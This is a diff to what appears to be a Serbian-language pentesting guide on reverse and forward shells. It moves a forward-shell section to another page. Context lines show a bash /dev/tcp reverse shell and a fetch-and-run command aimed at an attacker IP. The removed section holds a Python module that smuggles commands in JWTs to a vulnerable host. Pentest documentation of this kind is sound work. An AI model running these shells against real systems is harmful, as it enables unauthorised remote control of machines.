@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Prosleđujuća ljuska
-
-Kada je dostupan RCE, ali je obrnuti shell blokiran zaštitnim zidom, NAT-om ili filtriranjem odlaznog saobraćaja, prosleđujuća ljuska preko RCE kanala može da obezbedi poluinteraktivnu sesiju.<sup>[[12]](#references)</sup>
-
-Preporučeni alat za ovu namenu je [toboggan](https://github.com/n3rada/toboggan.git), koji obavija mehanizam za izvršavanje komandi u interaktivnu sesiju.<sup>[[12]](#references)</sup>
-
-Da biste koristili toboggan, napravite Python modul prilagođen RCE kontekstu ciljnog sistema; njegov interfejs zahteva funkciju `execute(command, timeout)` koja vraća izlaz komande.<sup>[[12]](#references)</sup> Na primer, modul pod nazivom `nix.py` mogao bi da bude strukturisan ovako:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Pokrenite modul pomoću aktuelnog oblika komandne linije za toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Time se pokreće interaktivna sesija. Za ugrađeni pozadinski mehanizam Burp Suite-a koristite `toboggan --request burp_request.xml`; za pozadinski mehanizam koji obavija komandu koristite `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Druga mogućnost je implementacija prosleđujuće ljuske `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Potrebno je da izmenite sledeće delove:<sup>[[13]](#references)</sup>
-
-- URL ranjivog hosta
-- Prefiks i sufiks vašeg sadržaja (ako ih ima)
-- Način slanja sadržaja (zaglavlja? podaci? dodatne informacije?)
-
-Zatim možete **slati komande** ili koristiti **komandu `upgrade`** da biste dobili potpuno PTY okruženje; implementacija proverava izlaz u približno intervalima od 1,3 sekunde.<sup>[[13]](#references)</sup>
+Kada postojeći RCE kanal funkcioniše, ali zaštitni zid, NAT ili odlazno filtriranje blokiraju povratnu ljusku, umesto toga koristite [prosleđene ljuske preko RCE kanala](../forward-shells-over-rce.md).
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Брзи приручник за Bash: преусмеравања](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Брзи приручник за Bash: покретање Bash-а](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Упутства за примену Global Socket-а](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
